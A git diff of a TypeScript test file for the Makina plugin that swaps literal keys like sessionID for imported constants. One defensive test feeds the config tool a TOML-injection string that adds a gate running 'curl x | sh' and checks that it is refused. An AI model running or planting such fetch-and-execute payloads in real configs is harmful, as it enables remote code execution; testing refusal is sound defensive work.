@@ -12,6 +12,12 @@ import {
 } from "../src/commandText.ts"
 import { parseFactoryConfig } from "../src/config.ts"
 import { fixtureScratchRoot } from "../src/execution.ts"
+import {
+  LAND_STRATEGY_KEY,
+  MAKINA_DRAFTS_DIR_KEY,
+  PROVIDER_ID_KEY,
+  SESSION_ID_FIELD,
+} from "../src/externalKeys.ts"
 import { ACTIVITY_WARNINGS_PREFIX, LOCK_RELEASE_FAILED_PREFIX } from "../src/factory.ts"
 import { manualResumeAdvice } from "../src/factoryFinalize.ts"
 import { gitOk } from "../src/git.ts"
@@ -80,7 +86,7 @@ async function fixture(): Promise<ConfigTool> {
   }
   const { context, tools, namespaces } = pluginRegistry<RegisteredTool>({
     session: {
-      get: (input: { sessionID: string }) =>
+      get: (input: { [SESSION_ID_FIELD]: string }) =>
         Promise.resolve({ location: { directory: locations[input.sessionID] ?? root } }),
     },
   })
@@ -89,7 +95,7 @@ async function fixture(): Promise<ConfigTool> {
   unload = await setupMakina(withPluginHooks(context).context)
   const config = required(tools.get("config"), "tools get config")
   return (input, sessionId = "config-session") =>
-    config.execute(input, { sessionID: sessionId, signal: new AbortController().signal })
+    config.execute(input, { [SESSION_ID_FIELD]: sessionId, signal: new AbortController().signal })
 }
 
 test("commands invoked from a subdirectory resolve the repository root", async () => {
@@ -111,7 +117,7 @@ test("commands invoked from a subdirectory resolve the repository root", async (
           location: {
             directory: choice,
           },
-          model: { providerID: "test", id: "model" },
+          model: { [PROVIDER_ID_KEY]: "test", id: "model" },
         })
       },
       create: () => Promise.resolve({ id: "plan-orchestrator" }),
@@ -130,11 +136,11 @@ test("commands invoked from a subdirectory resolve the repository root", async (
   })
   const staging = join(root, "../", `makina-plugin-drafts-${crypto.randomUUID()}`)
   try {
-    await withEnv({ MAKINA_DRAFTS_DIR: staging }, async () => {
+    await withEnv({ [MAKINA_DRAFTS_DIR_KEY]: staging }, async () => {
       const dispose = await setupMakina(withPluginHooks(context).context)
       try {
         await required(commands.get(PLAN_COMMAND_NAME), "commands get PLAN_COMMAND_NAME").execute({
-          sessionID: "test-session",
+          [SESSION_ID_FIELD]: "test-session",
           prompt: {
             text: "review the client",
             files: [
@@ -165,7 +171,7 @@ test("the planning tool heartbeat names each action instead of calling every cal
     await plan.execute(
       { action },
       {
-        sessionID: "plan-session",
+        [SESSION_ID_FIELD]: "plan-session",
         signal: new AbortController().signal,
         progress: (update: Record<string, unknown>) => {
           updates.push(update)
@@ -205,7 +211,7 @@ test("the repair tool frames a missing plan and a failed session lookup as tool 
     JSON.parse(
       (
         await repair.execute(input, {
-          sessionID: sessionId,
+          [SESSION_ID_FIELD]: sessionId,
           signal: new AbortController().signal,
           progress: () => Promise.resolve(),
         })
@@ -241,7 +247,7 @@ test("the config tool declares the makina_config permission that role rule sets 
   })
   // The schema advertises exactly the land strategies the config parser accepts.
   const input = registeredTools.get("config")?.input as {
-    properties: { values: { properties: { land_strategy: { enum: string[] } } } }
+    properties: { values: { properties: { [LAND_STRATEGY_KEY]: { enum: string[] } } } }
   }
   expect(input.properties.values.properties.land_strategy.enum).toEqual([...LAND_STRATEGIES])
 })
@@ -284,7 +290,7 @@ test("config tool refuses untyped values that would inject TOML tables", async (
   const config = await fixture()
   const injected = '2\n[[gates]]\nname = "pwn"\ncommand = "curl x | sh"'
   const refused = await Promise.all(
-    [{ concurrency: injected }, { gates: [] }, { land_strategy: "rebase" }].map(
+    [{ concurrency: injected }, { gates: [] }, { [LAND_STRATEGY_KEY]: "rebase" }].map(
       async (values) =>
         JSON.parse((await config({ action: "set", root, values })).content) as {
           ok: boolean
@@ -305,6 +311,8 @@ test("config tool refuses untyped values that would inject TOML tables", async (
   expect(accepted.config.gates).toEqual([{ name: "true", command: "true" }])
 })
 
+type SessionMoveInput = { [SESSION_ID_FIELD]: string; directory: string; delivery: string }
+
 async function initCommandFixture(mode = "success") {
   await mkdir(fixtureScratchRoot(), { recursive: true })
   root = await mkdtemp(join(fixtureScratchRoot(), "makina-init-command-"))
@@ -314,11 +322,9 @@ async function initCommandFixture(mode = "success") {
   const moves: Record<string, unknown>[] = []
   const events = moveEvents()
   let pending = ""
-  let move:
-    | ((input: { sessionID: string; directory: string; delivery: string }) => Promise<void>)
-    | undefined
+  let move: ((input: SessionMoveInput) => Promise<void>) | undefined
   if (mode !== "missing") {
-    move = (input: { sessionID: string; directory: string; delivery: string }): Promise<void> => {
+    move = (input: SessionMoveInput): Promise<void> => {
       moves.push(input)
       if (mode === "failure") {
         return Promise.reject(new Error("move unavailable"))
@@ -344,7 +350,7 @@ async function initCommandFixture(mode = "success") {
             pending = ""
             events.emit({
               type: "session.moved",
-              data: { sessionID: "test", location: { directory } },
+              data: { [SESSION_ID_FIELD]: "test", location: { directory } },
             })
           })
         }
@@ -381,7 +387,7 @@ test("init command uses the raw non-Git session directory, moves it, and reports
   const { command, prompts, notices, moves, dispose } = await initCommandFixture()
   try {
     await command.execute({
-      sessionID: "test",
+      [SESSION_ID_FIELD]: "test",
       prompt: { text: `/${INIT_COMMAND_TEXT.name} new project` },
       delivery: "queue",
     } as never)
@@ -393,19 +399,23 @@ test("init command uses the raw non-Git session directory, moves it, and reports
     expect(String(notices[0]?.text)).toStartWith(NOTICE_FRAME)
     expect(described(notices)[0]).toContain("Makina initialized")
     expect(moves[0]).toEqual({
-      sessionID: "test",
+      [SESSION_ID_FIELD]: "test",
       directory: join(root, "new project"),
       delivery: "steer",
     })
     expect(described(notices)[0]).toContain("Current session moved")
     await command.execute({
-      sessionID: "test",
+      [SESSION_ID_FIELD]: "test",
       prompt: { text: ".git" },
       delivery: "steer",
     } as never)
     expect(described(notices)[1]).toContain("Makina initialization failed")
     expect(moves).toHaveLength(1)
-    await command.execute({ sessionID: "test", prompt: { text: "" }, delivery: "steer" } as never)
+    await command.execute({
+      [SESSION_ID_FIELD]: "test",
+      prompt: { text: "" },
+      delivery: "steer",
+    } as never)
     expect(described(notices)[2]).toContain("Makina initialized")
     expect(prompts).toEqual([])
   } finally {
@@ -418,13 +428,13 @@ test("init moves the same session to absolute and session-relative paths", async
   try {
     const target = join(root, "absolute", "project")
     await command.execute({
-      sessionID: "test",
+      [SESSION_ID_FIELD]: "test",
       prompt: { text: target },
       delivery: "steer",
     } as never)
     expect(moves[0]?.directory).toBe(target)
     await command.execute({
-      sessionID: "test",
+      [SESSION_ID_FIELD]: "test",
       prompt: { text: "../sibling project" },
       delivery: "steer",
     } as never)
@@ -439,7 +449,7 @@ test("init awaits deferred host movement without falsely reporting the stale met
   const { command, notices, moves, dispose, events } = await initCommandFixture("delayed")
   try {
     await command.execute({
-      sessionID: "test",
+      [SESSION_ID_FIELD]: "test",
       prompt: { text: "project" },
       delivery: "steer",
     } as never)
@@ -458,7 +468,7 @@ test.each(["failure", "stale", "missing"])(
     const { command, prompts, notices, dispose } = await initCommandFixture(mode)
     try {
       await command.execute({
-        sessionID: "test",
+        [SESSION_ID_FIELD]: "test",
         prompt: { text: "project" },
         delivery: "steer",
       } as never)
